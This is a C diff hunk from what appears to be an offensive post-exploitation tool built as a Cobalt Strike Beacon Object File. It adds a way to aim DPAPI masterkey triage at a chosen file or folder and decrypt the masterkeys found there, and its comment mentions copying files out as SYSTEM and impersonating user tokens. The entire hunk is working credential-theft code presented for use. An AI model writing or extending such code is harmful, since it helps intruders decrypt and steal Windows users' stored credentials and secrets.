@@ -351,6 +351,32 @@ BOOL triage_user_masterkeys(MASTERKEY_CACHE* cache,
         }
     }
 
+    /* If a target file/folder is specified, triage it directly instead of
+     * enumerating user profiles (lets SYSTEM copy files out, then run the
+     * RPC under an impersonated user token) */
+    if (target) {
+        DWORD attrs;
+#ifdef BOF
+        attrs = KERNEL32$GetFileAttributesW(target);
+#else
+        attrs = GetFileAttributesW(target);
+#endif
+        if (attrs == INVALID_FILE_ATTRIBUTES) {
+            BeaconPrintf(CALLBACK_ERROR, "[!] Target path not found or not accessible\n");
+            if (dc_alloc) intFree(dc_alloc);
+            return FALSE;
+        }
+        if (attrs & FILE_ATTRIBUTE_DIRECTORY)
+            enumerate_files(target, NULL, triage_masterkey_file_cb, &ctx);
+        else
+            triage_masterkey_file_cb(target, &ctx);
+
+        if (dc_alloc) intFree(dc_alloc);
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Processed %d masterkey files, decrypted %d\n",
+                     ctx.processed, ctx.decrypted);
+        return (ctx.decrypted > 0);
+    }
+
     /* Get all user profile directories */
     int user_count = 0;
     wchar_t** users = get_user_folders(&user_count);
